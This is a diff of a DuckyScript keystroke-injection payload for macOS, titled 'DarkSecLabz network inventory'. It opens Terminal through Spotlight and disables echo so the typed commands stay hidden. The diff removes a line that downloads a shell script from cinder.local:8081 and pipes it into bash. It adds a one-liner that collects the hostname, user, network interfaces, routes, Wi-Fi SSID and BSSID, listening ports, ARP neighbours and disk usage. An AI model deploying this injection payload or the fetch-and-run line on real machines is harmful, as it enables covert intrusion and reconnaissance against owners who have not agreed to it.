@@ -1,14 +1,14 @@
 REM DarkSecLabz network inventory (macOS)
-REM Read-only local network report. No passwords, PSKs or keychain access.
-REM Authorized use only.
+REM Offline: runs directly in Terminal.app. No curl or server.
+REM Read-only. No passwords, PSKs or keychain access.
 DELAY 800
 GUI SPACE
 DELAY 500
 STRING terminal
 ENTER
 DELAY 1400
-STRING clear; stty -echo
+STRING clear; printf '[*] collecting network inventory...\n'; stty -echo
 ENTER
 DELAY 300
-STRING command -v curl>/dev/null&&curl -4 --noproxy '*' -fsSL --retry 2 --http1.1 http://cinder.local:8081/network-inventory.sh|bash;stty echo</dev/tty
+STRING echo DARKSECLABZ NETWORK; echo HOST $(hostname); echo USER $(whoami); echo KERNEL $(uname -srm); echo; echo INTERFACES; ifconfig | grep -E '^[a-z0-9]+:|inet '; echo; echo ROUTES; netstat -rn | head -30; echo; echo WIFI; /System/Library/PrivateFrameworks/Apple80211.framework/Versions/Current/Resources/airport -I 2>/dev/null | grep -E 'SSID|BSSID|channel|agrCtlRSSI|link auth'; networksetup -getairportnetwork en0 2>/dev/null; echo; echo PORTS; netstat -an | grep LISTEN | head -30; echo; echo NEIGH; arp -an | head -25; echo; echo STORAGE; df -h | head -12; stty echo </dev/tty
 ENTER
